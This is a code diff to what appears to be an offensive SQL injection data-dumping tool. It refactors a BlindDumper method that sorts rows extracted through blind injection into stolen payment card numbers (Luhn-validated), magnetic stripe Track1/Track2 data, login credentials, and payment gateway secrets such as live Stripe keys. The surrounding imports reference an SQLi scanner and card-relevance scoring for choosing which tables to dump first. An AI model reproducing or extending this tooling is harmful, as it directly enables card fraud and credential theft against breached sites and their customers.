@@ -34,10 +34,14 @@ from sqli_scanner import SQLiResult, SQLiScanner
 
 # v5.0: Import card column scoring for priority table ordering
 try:
-    from auto_dumper import score_card_relevance, ALL_TRACK_PATTERNS, TRACK1_PATTERN, TRACK2_PATTERN
+    from auto_dumper import (
+        score_card_relevance, ALL_TRACK_PATTERNS, TRACK1_PATTERN, TRACK2_PATTERN,
+        categorize_row as _categorize_row_shared,
+    )
 except ImportError:
     score_card_relevance = None
     ALL_TRACK_PATTERNS = []
+    _categorize_row_shared = None
 
 
 # ====================== DATA CLASSES ======================
@@ -1197,17 +1201,27 @@ class BlindDumper:
 
     def _categorize_row(self, row: Dict[str, str], result: BlindDumpResult):
         """Categorize extracted data into cards, credentials, and gateway keys.
-        
-        v5.0: Also detects Track1/Track2 magnetic stripe data.
+
+        Delegates to the shared ``categorize_row()`` in auto_dumper so that
+        every injection method applies the exact same extraction patterns
+        (Stripe/AWS/tokenized/Adyen/Square/Flutterwave keys, Luhn-validated
+        card numbers, masked PANs, Track1/Track2 data, credential columns,
+        gateway key columns — all in one canonical function).
         """
+        if _categorize_row_shared is not None:
+            cat = _categorize_row_shared(row)
+            result.card_data.extend(cat["card_data"])
+            result.credentials.extend(cat["credentials"])
+            result.gateway_keys.extend(cat["gateway_keys"])
+            return
+
+        # ── Fallback: inline logic (only used if auto_dumper import fails) ──
         row_lower = {k.lower(): v for k, v in row.items()}
         
-        # Check for card data patterns
         card_entry = {}
         for col, val in row_lower.items():
             if not val:
                 continue
-            # Card numbers (13-19 digits, possibly with spaces/dashes)
             clean_val = re.sub(r'[\s\-]', '', val)
             if re.match(r'^\d{13,19}$', clean_val) and self._luhn_check(clean_val):
                 card_entry["card_number"] = val
@@ -1217,20 +1231,16 @@ class BlindDumper:
                 card_entry["expiry"] = val
             elif any(k in col for k in ["holder", "cardholder", "name_on"]):
                 card_entry["cardholder"] = val
-            
-            # v5.0: Track data detection
             if ALL_TRACK_PATTERNS:
                 for track_pat, track_type in ALL_TRACK_PATTERNS:
                     if track_pat.search(val):
                         card_entry["track_data"] = val
                         card_entry["track_type"] = track_type
-                        logger.info(f"🔥 {track_type} data found in blind dump: {col}")
                         break
         
         if card_entry.get("card_number") or card_entry.get("track_data"):
             result.card_data.append(card_entry)
         
-        # Check for credentials
         cred_entry = {}
         for col, val in row_lower.items():
             if not val:
@@ -1245,7 +1255,6 @@ class BlindDumper:
         if cred_entry.get("password") or (cred_entry.get("email") and cred_entry.get("username")):
             result.credentials.append(cred_entry)
         
-        # Check for gateway keys
         for col, val in row_lower.items():
             if not val or len(val) < 8:
                 continue
@@ -1255,16 +1264,11 @@ class BlindDumper:
                 "client_id", "client_secret", "consumer_key",
             ]):
                 result.gateway_keys.append({
-                    "column": col,
-                    "value": val,
-                    "source": "blind_dump",
+                    "column": col, "value": val, "source": "blind_dump",
                 })
-            # Also check values that look like API keys
             if re.match(r'^(sk_live_|pk_live_|sk_test_|pk_test_)', val):
                 result.gateway_keys.append({
-                    "column": col,
-                    "value": val,
-                    "source": "blind_dump",
+                    "column": col, "value": val, "source": "blind_dump",
                 })
 
     @staticmethod
